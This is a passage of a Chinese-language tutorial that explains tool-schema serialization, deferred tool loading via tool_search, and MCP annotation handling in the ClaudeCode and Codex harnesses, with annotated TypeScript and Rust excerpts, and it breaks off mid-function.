+    <em>一句话版本：<strong>「这个工具有 <code>cache_control</code> 就把它带上，没有的话这一行当不存在。」</strong>——够用了，下面是为什么。</em><br><br>
+    前面我们讲过<strong>无条件展开</strong>——<code>{ ...a, ...b }</code> 是「把 a 和 b 的字段全倒进新对象里」。这一行是它的进阶版：<strong>「先判断，成立才展开」</strong>。它靠两个 JS 的怪癖拼出来：<br><br>
+    <strong>怪癖一：<code>&amp;&amp;</code> 不返回 true/false，它返回<em>操作数本身</em>。</strong>（C++ 的 <code>&amp;&amp;</code> 老老实实给你一个 <code>bool</code>，JS 不是。）规则是：<code>X &amp;&amp; Y</code> —— <em>X 为假 → 直接返回 X（这里就是 <code>undefined</code>）；X 为真 → 返回 Y</em>。所以：
+    <ul>
+      <li>工具<em>有</em> <code>cache_control</code> → 整个括号求值成 <code>{ cache_control: ... }</code> 这个<strong>对象</strong>；</li>
+      <li>工具<em>没有</em> → 整个括号求值成 <code>undefined</code>。</li>
+    </ul>
+    <strong>怪癖二：展开一个 <code>undefined</code>，等于什么都没发生。</strong><code>{ ...undefined }</code> 不报错、不加字段，就是个空操作（no-op）。<br><br>
+    两个怪癖一合，整行的意思就是一句大白话：<strong>「如果这个工具有 <code>cache_control</code>，就把它带上；没有的话，这一行当不存在。」</strong><br><br>
+    <strong>C++ 里怎么写同一件事？</strong>没有对应语法，只能老实写成两句：
+    <pre><code>Schema out{ schema.name, schema.description, schema.input_schema };
+if (schema.cache_control) out.cache_control = *schema.cache_control;   // 有才填
+return out;</code></pre>
+    <strong>JS 把这个 <code>if</code> 压进了对象字面量里</strong>，所以你能在「一次性构造出整个返回值」的同时做条件判断——不用先造一个半成品对象、再回头补字段。<em>见到 <code>...(cond &amp;&amp; {...})</code>，就读成「有条件地加上这个字段」。</em>这个写法在 TS 项目里到处都是，认一次就够了。
+  </div>
+
+  <p>语法清了，再看它的<strong>形状</strong>，这才是真正值钱的地方：<strong>它不是「在每个字段的开关里各判断一遍 provider」，而是在「所有工具 schema 必经的这一个出口」上做<em>正向白名单</em>剥离。</strong>白名单里只有四个键（<code>name</code> / <code>description</code> / <code>input_schema</code> / <code>cache_control</code>），其余一律砍掉。妙在哪？<strong>连以后新加的 beta 字段也自动被这道闸门覆盖住了</strong>——加新字段的人<em>不需要记得</em>回来改这里，忘了也不会出事。道理很朴素：与其在 50 个地方各写一遍条件判断，不如在唯一的出口函数里过滤一次。这种「唯一出口 + 白名单」的 choke point（咽喉点：所有流量都必须经过的那个窄口）设计，是 harness 里非常值钱的一招。</p>
+
+  <p>同一个函数里还有一个「同一份 schema、两种对外形态」的例子：</p>
+
+  <pre><code>// src/utils/api.ts:87-90
+const SWARM_FIELDS_BY_TOOL: Record&lt;string, string[]&gt; = {
+  [EXIT_PLAN_MODE_V2_TOOL_NAME]: ['launchSwarm', 'teammateCount'],
+  [AGENT_TOOL_NAME]: ['name', 'team_name', 'mode'],
+}</code></pre>
+
+  <p><strong>这三行里有两个 TS 写法值得停一下</strong>（词汇表里没覆盖，就地讲）：</p>
+  <ul>
+    <li><strong><code>Record&lt;string, string[]&gt;</code></strong>：<code>Record&lt;K, V&gt;</code> 是 TypeScript 内置的一个<em>工具类型</em>，意思就是<strong>「一个对象，键的类型是 K，值的类型是 V」</strong>。这里＝「键是字符串，值是字符串数组」——说白了就是一张字典（<code>std::unordered_map&lt;std::string, std::vector&lt;std::string&gt;&gt;</code>，Python 里是 <code>dict[str, list[str]]</code>）。（回想上一节讲的：JS 对象在运行时本来就是个哈希表，所以「对象类型」和「map 类型」在 TS 里其实是同一件事的两种说法。）</li>
+    <li><strong>键上的方括号 <code>[EXIT_PLAN_MODE_V2_TOOL_NAME]:</code></strong>：叫「计算属性名」——<strong>方括号里那个东西的<em>值</em>才是键名</strong>，而不是字面上的 "EXIT_PLAN_MODE_V2_TOOL_NAME" 这串字符。因为工具名都存在常量里（前面讲过，为了避免循环依赖），所以这里必须用方括号把常量的值取出来当键。<em>不加方括号，你就会得到一个名字叫 "EXIT_PLAN_MODE_V2_TOOL_NAME" 的键——那是个 bug。</em></li>
+  </ul>
+
+  <p>这张表的用途：没开 swarm（多 agent 协作）功能时，<code>filterSwarmFieldsFromSchema()</code>（<code>api.ts:96-117</code>）会在运行时从生成好的 JSON Schema 的 <code>properties</code> 里把这几个 key <code>delete</code> 掉。<strong>Zod 定义只有一份，但对外可以是两种形状</strong>——省下的正是那几个参数的 token。</p>
+
+  <h3>Codex 的序列化，以及一条很反常的路</h3>
+
+  <p>Codex 这边简单得多，就是 <code>serde_json::to_value</code>——因为 <code>#[serde(tag = "type")]</code> 已经把 <code>"type": "function"</code> 这类标签自动加好了：</p>
+
+  <pre><code>// codex-rs/tools/src/tool_spec.rs:74
+pub fn create_tools_json_for_responses_api(
+    tools: &amp;[ToolSpec],
+) -&gt; Result&lt;Vec&lt;Value&gt;, serde_json::Error&gt; {
+    let mut tools_json = Vec::new();
+    for tool in tools {
+        let json = serde_json::to_value(tool)?;
+        tools_json.push(json);
+    }
+    Ok(tools_json)
+}</code></pre>
+
+  <p>这段代码要做的事一句话就说完：<em>挨个把工具转成 JSON，装进一个数组返回。</em>唯一要认的符号是 <code>to_value(tool)</code> 后面那个 <strong><code>?</code></strong>——它读作：<strong>「如果这一步出错，就立刻把错误原样 return 出去；没出错，就把值取出来接着用。」</strong>它压掉的是这种到处都要写一遍的样板：</p>
+
+  <pre><code>// C++ 里同一件事，得手写两行
+auto r = f();
+if (!r) return r.error();   // 出错了：原样往上返
+// 没出错：下面接着用 r 里的值</code></pre>
+
+  <p>这是 Rust 代码里最常见的符号之一，见到就这么读。</p>
+
+  <p>但真正有意思的是 client 那一层，有<strong>两条完全不同的路</strong>。看代码之前，先把 <strong>role</strong> 这个词坐实——不然下面那段一定会卡：</p>
+
+  <div class="note">
+    <strong>回忆一下请求的形状（第一张图画过，这里正式用上）。</strong>你发给模型的东西，主体是两块：<br>
+    ① 一个 <code>tools</code> 字段——<em>工具清单</em>，本页讲了一整页的那个东西；<br>
+    ② 一个 <code>messages</code>（OpenAI 新 API 里叫 <code>input</code>）<strong>数组</strong>——<em>对话本身</em>。数组里每一条消息都有个 <code>role</code> 字段，标明「这句话是谁说的」：<br>
+    <ul>
+      <li><code>role: "system"</code>——系统提示，定规矩的那段话（「你是一个编程助手，你必须……」）。</li>
+      <li><code>role: "user"</code>——你说的话。<em>工具执行结果（tool_result）也塞在这一类消息里</em>。</li>
+      <li><code>role: "assistant"</code>——模型自己之前说过的话（包括它发出的 tool_use 请求）。</li>
+      <li><code>role: "developer"</code>——OpenAI 新一代 API（Responses API）里多出来的一个角色：<strong>「开发者指令」，分量介于 system 和 user 之间</strong>。可以粗暴理解成「第二种 system 消息」。</li>
+    </ul>
+    <strong>形状还是那个消息数组（<code>std::vector&lt;Message&gt;</code>），<code>Message</code> 里有个 <code>role</code> 枚举字段。</strong>（完整版见 <a href="../foundations/f2-how-llm-is-called.html">前置2 · LLM 怎么被调用</a>。）<br><br>
+    <strong>还有一个词：Responses API。</strong>它是 OpenAI 比较新的一套接口形状（相对于老的 Chat Completions）。Codex 里到处出现的 <code>ResponsesApiTool</code>、<code>create_tools_json_for_responses_api</code> 就是在拼这套接口要的 JSON。而下面这个 <strong>Responses <em>Lite</em></strong>，是它的一个<strong>精简变体</strong>：<em>不支持标准的 <code>tools</code> 字段</em>。记住这一句，下面那段代码就通了。
+  </div>
+
+  <pre><code>// codex-rs/core/src/client.rs:841
+let tools = create_tools_json_for_responses_api(&amp;prompt.tools)?;
+let (instructions, tools) = if model_info.use_responses_lite {
+    let mut prefix = vec![ResponseItem::AdditionalTools {
+        id: None,
+        role: "developer".to_string(),
+        tools,
+    }];
+    // ...把 base_instructions 也降级成一条 developer 消息...
+    input.splice(0..0, prefix);
+    (String::new(), None)          // ← tools 字段设为 None，一个都不放
+} else {
+    (prompt.base_instructions.text.clone(), Some(tools))   // ← 正常：放进 tools 字段
+};</code></pre>
+
+  <p>现在这段可以逐行读了。正常路（<code>else</code> 分支）是：工具进请求的 <code>tools</code> 字段，就像第一张图画的那样。但如果模型的元数据（<code>model_info</code>，那份写在 <code>models.json</code> 里的模型能力表）说 <code>use_responses_lite</code> 为真——<strong>工具就被塞进<em>对话数组的最开头</em>，伪装成一条 <code>role: "developer"</code> 的消息，而 <code>tools</code> 字段留空（<code>None</code>）。</strong>（<code>input.splice(0..0, prefix)</code> ＝「在下标 0 处插入 prefix 这一串」，≈ C++ 的 <code>v.insert(v.begin(), ...)</code>。）连 system prompt 也一起降级成 developer 消息。这时候服务端托管的工具（<code>web_search</code>）也一并不发（注释：<em>"Responses Lite accepts schemas for client-executed tools, not hosted Responses tools."</em>，<code>spec_plan.rs:293-299</code>）。</p>
+
+  <p>这条路存在的意义很朴素：<strong>不是所有模型端点都支持标准的工具字段，那就把工具「讲」给模型听</strong>——把那份 JSON 当成一段开发者说的话，塞进对话里。这也侧面印证了本页的主线——<em>所谓「工具定义」，说到底不过是请求里的一段文本。</em></p>
+
+  <h2 id="progressive">省预算的刀：渐进式披露（两边收敛到同一把刀）</h2>
+
+  <p><strong>前面欠的账，这里还。</strong>开篇结论框里那个 <code>defer_loading</code>、词汇表里那个「元工具」、Codex 那档 <code>ToolExposure::Deferred</code>——讲的都是这一节的东西。这是两个项目最惊人的趋同点：面对「工具太多、全带上必爆」，他们给出了<em>一模一样</em>的答案：</p>
+
+  <div class="key">
+    <span class="l">渐进式披露</span>
+    <strong>把工具分成「少数常驻」和「多数藏起来」，再给模型一个 <code>tool_search</code> 元工具，让它<em>按需</em>把要用的工具 schema 现场捞进上下文。</strong>连 wire 上那个字段名 <code>defer_loading</code> 都撞了。
+  </div>
+
+  <p>用图书馆打比方：你桌上只放几本常用书（Read / Bash / Edit…），其余几百本在书库里。你要查什么，先翻目录（<code>tool_search</code>），点名要哪本，管理员再给你搬过来放桌上。<strong>而不是把整个书库搬到你桌上。</strong></p>
+
+  <figure>
+    <svg viewBox="0 0 800 240" role="img" aria-label="渐进式披露：常驻工具、延迟工具池、tool_search 元工具">
+      <defs>
+        <marker id="a3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+
+      <rect class="box-hi" x="16" y="28" width="220" height="60" rx="6"/>
+      <text class="lbl-hi" x="126" y="52" text-anchor="middle">Direct · 常驻上下文</text>
+      <text class="cap" x="126" y="74" text-anchor="middle">少数核心工具 + tool_search 自己</text>
+
+      <rect class="box dashed" x="16" y="150" width="220" height="60" rx="6"/>
+      <text class="lbl" x="126" y="174" text-anchor="middle">Deferred · 藏起来</text>
+      <text class="cap" x="126" y="196" text-anchor="middle">其余工具 · 所有 MCP 默认在此</text>
+
+      <rect class="box" x="316" y="90" width="170" height="58" rx="6"/>
+      <text class="lbl mono" x="401" y="114" text-anchor="middle">tool_search</text>
+      <text class="cap" x="401" y="134" text-anchor="middle">CC 关键词打分 / CX BM25</text>
+
+      <rect class="box-hi" x="566" y="90" width="218" height="58" rx="6"/>
+      <text class="lbl-hi" x="675" y="114" text-anchor="middle">命中的 schema</text>
+      <text class="cap" x="675" y="134" text-anchor="middle">临时注入这一次调用</text>
+
+      <g class="arrow">
+        <path d="M236 62 Q290 76 316 106" marker-end="url(#a3)"/>
+        <path class="dashed" d="M236 180 Q290 164 316 132" marker-end="url(#a3)"/>
+        <path d="M486 119 L562 119" marker-end="url(#a3)"/>
+      </g>
+      <text class="cap" x="316" y="180">模型发起 tool_search（它自己属于常驻集）→ 在延迟池里检索 →</text>
+      <text class="cap" x="316" y="200">只有被点名的 schema 才进上下文，其余继续躺着不花钱</text>
+    </svg>
+    <figcaption>两个项目从不同的语言、不同的架构出发，独立收敛到同一形状。</figcaption>
+  </figure>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 阈值触发 + 关键词打分</h4>
+      <p>MCP 工具默认全部延迟；另有约 20 个内置工具自己声明 <code>shouldDefer: true</code>（WebFetch / WebSearch / NotebookEdit / TodoWrite / AskUserQuestion / Task* / Cron* …）。<strong>turn-1 必须可见的核心不延迟</strong>：Bash / Read / Edit / Write / Glob / Grep / Agent / Skill / ToolSearch。</p>
+      <span class="src">src/tools/ToolSearchTool/prompt.ts:62</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> BM25 + 开关一开，MCP 清零</h4>
+      <p>转成 <code>Deferred</code> 时把 <code>defer_loading = Some(true)</code>、<code>output_schema = None</code>（<code>tool_search.rs:30-64</code>）。检索用 <code>bm25</code> 这个 crate，把工具名、去下划线的名、description、连 schema 里每个参数名都拍平进检索文本。</p>
+      <span class="src">core/src/tools/handlers/tool_search.rs:74</span>
+    </div>
+  </div>
+
+  <h3>谁该被藏起来</h3>
+
+  <pre><code>// src/tools/ToolSearchTool/prompt.ts:62-108（节选）
+export function isDeferredTool(tool: Tool): boolean {
+  if (tool.alwaysLoad === true) return false          // MCP 可用 _meta 反悔：强制常驻
+  if (tool.isMcp === true) return true                // MCP 工具默认全部延迟
+  if (tool.name === TOOL_SEARCH_TOOL_NAME) return false
+  // ...若干 feature 特判...
+  return tool.shouldDefer === true
+}</code></pre>
+
+  <p>逻辑很直白。另外还有一种<em>动态</em>延迟：LSP（语言服务器）工具在初始化没完成时先 defer，好了再放进来（<code>services/api/claude.ts:783-793</code>）——<strong>「还没准备好的工具，先别让模型看见」，省得它调了失败。</strong></p>
+
+  <p>Codex 那边对 MCP 的处理最决绝：</p>
+
+  <pre><code>// codex-rs/core/src/mcp_tool_exposure.rs:19（节选）
+if !search_tool_enabled {
+    return McpToolExposure {
+        direct_tools: deferred_tools,     // 没开 tool_search：只好全部常驻
+        deferred_tools: None,
+    };
+}
+McpToolExposure {
+    direct_tools: Vec::new(),                                              // 开了 tool_search：
+    deferred_tools: (!deferred_tools.is_empty()).then_some(deferred_tools), // MCP 一个都不进初始上下文
+}</code></pre>
+
+  <p>读法：<code>Vec::new()</code> 是空数组；<code>(!x.is_empty()).then_some(x)</code> 是 Rust 惯用法——非空才包成 <code>Some(x)</code>，否则 <code>None</code>。<strong>开了 <code>tool_search</code>，MCP 工具一个都不进初始上下文，全部转入延迟池。</strong>这是对「装了 10 个 MCP server 就把上下文撑爆」的正面解法，一刀切得干干净净。</p>
+
+  <h3>什么时候才开这套机制</h3>
+
+  <p>CC 有一个确切阈值——<strong>延迟工具的估算体积超过 context window 的 10%</strong> 才自动开：</p>
+
+  <pre><code>// src/utils/toolSearch.ts
+export const DEFAULT_AUTO_TOOL_SEARCH_PERCENTAGE = 10   // :49  超 context 的 10% 就开
+export const CHARS_PER_TOKEN = 2.5                       // :99  token 计数 API 不可用时的字符 fallback
+const DEFAULT_UNSUPPORTED_MODEL_PATTERNS = ['haiku']     // :204 haiku 不支持 tool_reference 块</code></pre>
+
+  <div class="note">
+    <strong>说好的：<code>CHARS_PER_TOKEN</code> 这里是 <code>2.5</code>，前面 SkillTool 那里是 <code>4</code>——不是笔误。</strong><br><br>
+    这是<strong>两个文件里两个同名的常量</strong>（<code>src/utils/toolSearch.ts:99</code> vs <code>src/tools/SkillTool/prompt.ts:21</code>），彼此毫无关系，只是名字撞了。它们干的是同一件事：<em>拿字符数去估 token 数</em>（因为真去调 token 计数 API 又慢又费）。但<strong>估的文本不是同一种</strong>：
+    <ul>
+      <li><strong>Skill 列表是自然语言英文</strong>——英文散文的经验值大约是 <strong>4 字符 ≈ 1 token</strong>，所以那里写 4。</li>
+      <li><strong>工具 schema 是 JSON</strong>——满屏的 <code>{</code>、<code>"</code>、<code>:</code>、缩进，符号密度高，切出来的 token 又碎又多，<strong>一个 token 平均只覆盖 2~3 个字符</strong>，所以这里写 2.5。</li>
+    </ul>
+    <strong>而且这两个数字的「错误方向」都是安全的：</strong>字符除以一个<em>更小</em>的数 → 估出来的 token <em>更多</em> → 更早触发 tool search（保守）。<em>宁可早点开省预算的刀，也别等真的撑爆。</em>——本页末尾的对照表会把这两个常量并排列出来，你可以回去对一眼。
+  </div>
+
+  <p>另外两个常量也有故事。<code>['haiku']</code> 那行是<strong>负向判定</strong>——列出「不支持的模型」而不是「支持的模型」，意思是<em>新模型默认当作支持</em>，这样不用每出一个新模型就改代码。还有一条三方代理防护（<code>toolSearch.ts:299-311</code>，引用了 issue #30912）：如果用户没显式设开关、且 base URL 不是官方域名，就<strong>把 tool search 关掉</strong>——因为第三方网关很可能不认识 <code>tool_reference</code> 这种 beta 块，开了会直接报错。</p>
+
+  <p>Codex 的触发条件更简单：<strong>只要存在至少一个 <code>Deferred</code> 工具</strong>，就挂上 <code>tool_search</code>（<code>append_tool_search_executor</code>，<code>spec_plan.rs:959-981</code>），前提是模型元数据里 <code>supports_search_tool = true</code>（<code>models.json</code> 里当前所有模型都是 true）。</p>
+
+  <h3>检索怎么做：两边都是「土办法」，而且是故意的</h3>
+
+  <p>Codex 用 <strong>BM25</strong>（一个经典的关键词相关性打分算法，就是搜索引擎那一套）：</p>
+
+  <pre><code>// codex-rs/core/src/tools/handlers/tool_search.rs:74
+pub(crate) fn new(search_infos: Vec&lt;ToolSearchInfo&gt;) -&gt; Self {
+    // ...
+    let documents: Vec&lt;Document&lt;usize&gt;&gt; = search_infos.iter()
+        .map(|search_info| search_info.entry.search_text.clone())
+        .enumerate()
+        .map(|(idx, search_text)| Document::new(idx, search_text))
+        .collect();
+    let search_engine =
+        SearchEngineBuilder::&lt;usize&gt;::with_documents(Language::English, documents).build();
+    Self { search_infos, spec, search_engine }
+}</code></pre>
+
+  <p><code>|search_info| ...</code> 是 Rust 写<strong>闭包</strong>的样子——<em>就是前面讲过的那个东西：一小段能当值传来传去的代码</em>；<strong>竖线 <code>| |</code> 夹住的是它的参数</strong>（这里参数叫 <code>search_info</code>），竖线后面是它的函数体。<code>.iter().map(...).collect()</code> 则是「遍历 → 逐个变换 → 收集成新集合」的链式写法（就是一个 for 循环的三步，被压成了一行）——<strong>那个闭包，就是交给 <code>map</code> 的「每个元素该怎么变换」。</strong>这里就是把每个工具的检索文本做成一篇「文档」，喂给 BM25 引擎建索引。为了不每 turn 重建索引，还有个 <code>ToolSearchHandlerCache</code>（<code>:31-66</code>）按输入相等性复用。</p>
+
+  <p>检索文本是怎么造的？<strong>连 schema 里的参数名都索引进去了：</strong></p>
+
+  <pre><code>// codex-rs/tools/src/tool_search.rs:96
+fn append_function_search_text(tool: &amp;ResponsesApiTool, parts: &amp;mut Vec&lt;String&gt;) {
+    push_search_part(parts, tool.name.clone());
+    push_search_part(parts, tool.name.replace('_', " "));   // snake_case 拆成词
+    push_search_part(parts, tool.description.clone());
+    append_schema_search_text(&amp;tool.parameters, parts);      // 连 schema 一起索引
+}</code></pre>
+
+  <p>CC 那边是手写的关键词打分（<code>ToolSearchTool.ts:186-303</code>），规则很直白：</p>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>命中位置</th><th>加分</th><th>说明</th></tr></thead>
+      <tbody>
+        <tr><td>名字的某一段精确命中</td><td>MCP <strong>+12</strong> / 内置 <strong>+10</strong></td><td><code>parseToolName()</code> 会把 <code>mcp__server__action</code> 拆段、把 CamelCase 拆词</td></tr>
+        <tr><td>名字的某一段子串命中</td><td>MCP +6 / 内置 +5</td><td></td></tr>
+        <tr><td>全名兜底</td><td>+3</td><td>仅当上面都是 0 分时</td></tr>
+        <tr><td><code>searchHint</code> 命中</td><td>+4</td><td>就是契约里那个「3–10 词的能力短语」，词边界正则</td></tr>
+        <tr><td><code>description</code> 命中</td><td>+2</td><td>词边界正则</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>查询里 <code>+term</code> 前缀表示「必需词」（先做一遍 AND 预过滤）。输入 schema 是 <code>{ query: string, max_results?: number = 5 }</code>（<code>ToolSearchTool.ts:21-33</code>），另外支持一种特殊查询 <code>select:A,B,C</code>——直接按名字取。</p>
+
+  <div class="note">
+    <strong>顺手补一个词：向量嵌入（embedding）。</strong>我说这两个项目用的是「土办法」，得把「洋办法」也讲了，否则这句话对你等于没说。<strong>向量嵌入</strong>是当下语义搜索的主流：先用一个模型把每段文字压成一串数字坐标（几百上千维），意思相近的文字坐标也彼此靠近；搜索时把查询也变成坐标，找最近的几个返回。代价是要额外跑一个模型、常常得联网、结果还带点玄学。<br>
+    <strong>这两个项目都<em>不</em>用它</strong>，全用传统的<strong>词法检索</strong>（按词面匹配、按词频打分——BM25 和关键词打分都属于这一类）：纯本地、零网络、零额外模型，谁命中、为什么命中，一目了然、稳定可复现。对一个每天要跑几千次、还得让人信得过的 harness 来说，<em>这种土办法反而更合适</em>。
+  </div>
+
+  <h3>捞上来的 schema 怎么进上下文</h3>
+
+  <p>CC 的 <code>ToolSearch</code> 返回的不是文字，而是一种特殊的内容块：</p>
+
+  <pre><code>// src/tools/ToolSearchTool/ToolSearchTool.ts:456-465
+    return {
+      type: 'tool_result',
+      tool_use_id: toolUseID,
+      content: content.matches.map(name =&gt; ({
+        type: 'tool_reference' as const,
+        tool_name: name,
+      })),
+    } as unknown as ToolResultBlockParam</code></pre>
+
+  <p><code>tool_reference</code> 块是给<em>服务端</em>看的指令：「把这几个工具的完整 schema 展开进模型的上下文」。注意最后那个 <code>as unknown as ToolResultBlockParam</code>——这是 TypeScript 里的强制类型转换（<strong>约等于 C++ 的 <code>reinterpret_cast</code>，先擦成 <code>unknown</code> 再转过去，是绕过类型检查的暴力手法</strong>）。为什么要暴力？<em>因为 SDK 的类型定义里压根没有 <code>tool_reference</code> 这个形状——它是还没进正式 API 的 beta 结构。</em>这行代码本身就是「这是前沿功能」的物证。</p>
+
+  <h3>模型忘了先搜、直接调一个藏起来的工具，会怎样？</h3>
+
+  <p>这是最能体现 harness 气质的地方。CC 不是干巴巴报个错，而是<strong>把排障文档直接写进错误信息里给模型看</strong>：</p>
+
+  <pre><code>// services/tools/toolExecution.ts:583-597  buildSchemaNotSentHint()
+This tool's schema was not sent to the API — it was not in the discovered-tool set derived from message history.
+Without the schema in your prompt, typed parameters (arrays, numbers, booleans) get emitted as strings and the client-side parser rejects them.
+Load the tool first: call ToolSearch with query "select:&lt;name&gt;", then retry this call.</code></pre>
+
+  <p>翻译：「这个工具的 schema 没发给你，所以你写的数组/数字/布尔参数都变成了字符串、被客户端解析器拒了。先用 <code>ToolSearch</code> 带 <code>select:&lt;名字&gt;</code> 把它加载进来，再重试。」<strong>——一段给机器读的报错，写成了给人读的排障指南。</strong></p>
+
+  <p>同一条原则还有个佐证：<code>ToolSearch</code> 对一个<em>已经加载</em>的工具执行 <code>select:</code>，是无害的 no-op（<strong>不报错</strong>），源码注释说得明明白白：<em>「harmless no-op that lets the model proceed without retry churn」</em>（<code>ToolSearchTool.ts:359-362</code>）。</p>
+
+  <div class="key">
+    <span class="l">反复出现的设计原则</span>
+    <strong>宁可无害地满足模型的错误请求、把它引回正轨，也不要让它陷进重试死循环。</strong>模型不是你的下属，它不会看 changelog；<em>它唯一能读到的文档，就是你塞回给它的那段文本。</em>
+  </div>
+
+  <div class="note">
+    <strong>一个失败实验的墓碑，就留在代码注释里。</strong>CC 的 <code>searchHint</code> 那个字段——「3–10 词的能力短语」——在延迟工具清单里<em>其实并不渲染出来</em>。注释解释了为什么：<em>「Search hints are not rendered — the hints A/B (exp_xenhnnmn0smrx4, stopped Mar 21) showed no benefit.」</em>（<code>ToolSearchTool/prompt.ts:110-117</code>）。<strong>做了 A/B、结论是没用、于是不渲染，然后把这个结论连同实验编号留在代码里。</strong>它仍然参与打分（+4），只是不占 token。这种「把失败实验的结论写进注释」的做法，比任何设计文档都值钱。
+  </div>
+
+  <h2>MCP：把别人的工具接进来，是最脏的一段活</h2>
+
+  <p>前面反复提到 MCP 是第三方扩展工具的唯一正门。但「别人写的工具」意味着：名字可能重、可能超长、schema 可能是野的、描述可能塞满换行想搞你的清单排版。两边都为这件事写了不少防御代码。</p>
+
+  <h3>ClaudeCode：MCP 的 annotations 被直接接进宿主的行为</h3>
+
+  <pre><code>// src/services/mcp/client.ts:1766-1817（节选）
+      return toolsToProcess.map((tool): Tool =&gt; {
+        const fullyQualifiedName = buildMcpToolName(client.name, tool.name)
+        return {
+          ...MCPTool,                                   // ← 以 MCPTool 为基底，逐字段覆盖
+          name: skipPrefix ? tool.name : fullyQualifiedName,
+          mcpInfo: { serverName: client.name, toolName: tool.name },
+          isMcp: true,
+          searchHint: typeof tool._meta?.['anthropic/searchHint'] === 'string'
+              ? tool._meta['anthropic/searchHint'].replace(/\s+/g, ' ').trim() || undefined
+              : undefined,
+          alwaysLoad: tool._meta?.['anthropic/alwaysLoad'] === true,
+          async prompt() {
+            const desc = tool.description ?? ''
+            return desc.length &gt; MAX_MCP_DESCRIPTION_LENGTH
+              ? desc.slice(0, MAX_MCP_DESCRIPTION_LENGTH) + '… [truncated]'
+              : desc
+          },
+          isConcurrencySafe() { return tool.annotations?.readOnlyHint ?? false },
+          isReadOnly()        { return tool.annotations?.readOnlyHint ?? false },
+          isDestructive()     { return tool.annotations?.destructiveHint ?? false },
+          isOpenWorld()       { return tool.annotations?.openWorldHint ?? false },
+          inputJSONSchema: tool.inputSchema as Tool['inputJSONSchema'],
+          async checkPermissions() {
+            return { behavior: 'passthrough' as const, /* ...附带一条 addRules 建议... */ }
+          },
+          async call(args, context, _canUseTool, parentMessage, onProgress) { ... },
+        }
+      })</code></pre>
+
+  <p>（<code>?.</code> 是可选链——「前面是空就整体给 undefined，别崩」；<code>??</code> 是空值合并——「左边是 null/undefined 就取右边」，≈ 一个安全的默认值。<code>annotations</code> ＝ MCP 协议允许服务器给每个工具挂的一组<strong>自我申报的标签</strong>，比如「我是只读的」。）三个要点：</p>
+
+  <ul>
+    <li><strong>一个防注入的小细节</strong>：<code>searchHint</code> 从 <code>_meta['anthropic/searchHint']</code> 读进来时要 <code>replace(/\s+/g, ' ')</code> 折叠所有空白。注释解释：<em>「<code>_meta</code> is open to external MCP servers, and a newline here would inject orphan lines into the deferred-tool list」</em>——<strong>一个换行符就能往你的工具清单里注入一行假内容。</strong>这就是「第三方输入」四个字的分量。</li>
+    <li><strong>名字规范化</strong>：<code>buildMcpToolName()</code> 生成 <code>mcp__{server}__{tool}</code>（<code>mcpStringUtils.ts:50</code>）。有个环境变量能让 MCP 工具用原名（甚至覆盖内置工具），但 <code>mcpInfo</code> 里仍然保留原始的 server/tool 名，<code>getToolNameForPermissionCheck()</code>（<code>:64-71</code>）保证<strong>权限规则永远按全限定名匹配</strong>——这样「deny 规则 <code>Write</code>」就不会误伤一个恰好也叫 <code>Write</code> 的 MCP 工具，反过来也不会被绕过。</li>
+    <li><strong>权限一律 <code>passthrough</code></strong>：MCP 工具没有内置权限逻辑，全部交给通用权限系统，并附带一条「要不要加条允许规则」的建议给 UI。</li>
+  </ul>
+
+  <h3>插曲：<code>openWorldHint</code> 到底是什么，谁在听它的</h3>
+
+  <p>上面那四行 <code>isXxx()</code> 里，<code>readOnlyHint</code>（只读）、<code>destructiveHint</code>（破坏性）望文生义。但 <code>openWorldHint</code> 是个 MCP 协议里的专有说法，不解释就是个哑谜——它值得单独一节，因为<strong>顺着它能挖出两个项目的一处真实分歧</strong>。</p>
+
+  <p><strong>什么叫「open world（开放世界）」？</strong>MCP 用它区分两类工具：</p>
+  <ul>
+    <li><strong>封闭世界</strong>：这个工具的作用范围是有界的、可控的——比如一个「记事本」工具，读写的就是它自己那个小数据库，天塌下来也就那点事。</li>
+    <li><strong>开放世界（<code>openWorldHint: true</code>）</strong>：这个工具会伸手去够<em>你控制不了的外部世界</em>——联网搜索、调别人的 API、发一封邮件、往公网发一个请求。<strong>它的后果不可预料、不可回滚，而且可能把你的数据带出去。</strong></li>
+  </ul>
+
+  <p>所以这个 hint 天然是一个<strong>安全信号</strong>。那么，两个 harness 拿它干什么了？——答案很不一样，我把源码翻了一遍：</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span>：只有 readOnly 真进了调度</h4>
+      <p><strong><code>readOnlyHint</code> 是有牙齿的</strong>：它同时喂给 <code>isReadOnly</code> <em>和</em> <code>isConcurrencySafe</code>（只读所以能并发）——直接影响后面「并发分批」的调度决策。<br>
+      <strong>但 <code>destructiveHint</code> / <code>openWorldHint</code> 的下游，翻遍仓库只有「展示」</strong>：MCP 工具列表里打一个 <code>"open-world"</code> / <code>"destructive"</code> 标签（<code>MCPToolListView.tsx:62-73</code>）、详情页显示一句 <code>[open-world]</code>（<code>MCPToolDetailView.tsx:108,116</code>）、<code>--print</code> 模式把它们输出成 JSON 的 <code>annotations</code> 字段（<code>cli/print.ts:1660-1663</code>）。<strong>——它是给<em>人</em>看的标签，不是给调度器和权限引擎看的开关。</strong></p>
+      <span class="src">src/components/mcp/MCPToolListView.tsx:62-73 · src/cli/print.ts:1660-1663</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span>：openWorld 直接决定要不要问你</h4>
+      <p>同一个 hint，在 Codex 这边是<strong>真的参与审批判定</strong>的：一个 MCP 工具调用要不要弹出来问用户，就靠 <code>requires_mcp_tool_approval()</code> 这十几行算出来。见下方代码。</p>
+      <span class="src">codex-rs/core/src/mcp_tool_call.rs:2162</span>
+    </div>
+  </div>
+
+  <pre><code>// codex-rs/core/src/mcp_tool_call.rs:2162
+fn requires_mcp_tool_approval(annotations: Option&lt;&amp;ToolAnnotations&gt;) -&gt; bool {
+    let destructive_hint = annotations.and_then(|annotations| annotations.destructive_hint);
+    if destructive_hint == Some(true) {
+        return true;                       // ① 自称有破坏性 → 必须问
+    }
+
+    let read_only_hint = annotations
+        .and_then(|annotations| annotations.read_only_hint)
+        .unwrap_or(false);
+    if read_only_hint {
